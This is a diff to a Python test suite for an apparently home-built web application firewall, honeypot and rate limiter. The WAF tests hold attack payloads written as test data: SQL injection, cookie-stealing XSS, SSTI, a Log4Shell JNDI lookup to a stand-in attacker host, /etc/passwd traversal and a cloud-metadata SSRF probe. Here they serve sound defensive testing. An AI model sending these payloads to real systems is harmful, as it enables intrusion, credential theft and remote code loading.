@@ -26,11 +26,11 @@ def test_ssrf_allows_valid_public_https_url():
     ("path", "query", "body", "expected_type"),
     [
         ("/search", "q=1' UNION SELECT username,password FROM users--", "", "SQL_INJECTION"),
-        ("/comment", "", "<script>alert(document.cookie)</script>", "XSS_ATTACK"),
-        ("/api/render", "tpl={{7*7}}", "", "SSTI_INJECTION"),
-        ("/login", "", "${jndi:ldap://evil.example/a}", "LOG4SHELL_JNDI"),
+        ("/comment", "", "<script>alert(document.cookie)</script>", "XSS_INJECTION"),
+        ("/api/render", "tpl={{7*7}}", "", "SSTI_TEMPLATE_INJECTION"),
+        ("/login", "", "${jndi:ldap://evil.example/a}", "JNDI_LOG4SHELL"),
         ("/download", "file=../../../../etc/passwd", "", "PATH_TRAVERSAL"),
-        ("/redirect", "url=http://169.254.169", "", "SSRF_PROBE"),
+        ("/redirect", "url=http://169.254.169.254", "", "SSRF_PROBE"),
     ],
 )
 def test_waf_detects_modern_attack_payloads(path: str, query: str, body: str, expected_type: str):
@@ -53,23 +53,34 @@ def test_waf_allows_benign_traffic():
     )
     assert match is None
 
-def test_sliding_window_rate_limiter_blocks_burst():
-    limiter = SlidingWindowRateLimiter(max_requests=2, window_seconds=60)
+def test_sliding_window_rate_limiter_blocks_burst(monkeypatch):
+    from backend.config import get_settings
+
+    monkeypatch.setenv("RATE_LIMIT_REQUESTS", "2")
+    monkeypatch.setenv("RATE_LIMIT_WINDOW_SECONDS", "60")
+    get_settings.cache_clear()
+
+    limiter = SlidingWindowRateLimiter()
     assert limiter.check_ip("203.0.113.10").allowed is True
     assert limiter.check_ip("203.0.113.10").allowed is True
     blocked = limiter.check_ip("203.0.113.10")
     assert blocked.allowed is False
     assert blocked.retry_after_seconds >= 1
 
+    get_settings.cache_clear()
+
 def test_honeypot_probe_triggers_automatic_ip_ban(client):
+    from backend.config import get_settings
+
+    trap_path = next(iter(get_settings().HONEYPOT_PATHS))
     attacker_headers = {"X-Forwarded-For": "198.51.100.42"}
-    res1 = client.get("/shield/.env", headers=attacker_headers)
+    res1 = client.get(f"/shield{trap_path}", headers=attacker_headers)
     assert res1.status_code == 403
     assert res1.json()["attack_type"] == "HONEYPOT_TRAP"
 
     res2 = client.get("/shield/index.html", headers=attacker_headers)
     assert res2.status_code == 403
-    assert res2.json()["attack_type"] == "IP_BANNED"
+    assert res2.json()["attack_type"] == "BANNED_IP"
 
 def test_waf_rejects_oversized_payload_dos(client):
     oversized_body = "A" * 1_100_000
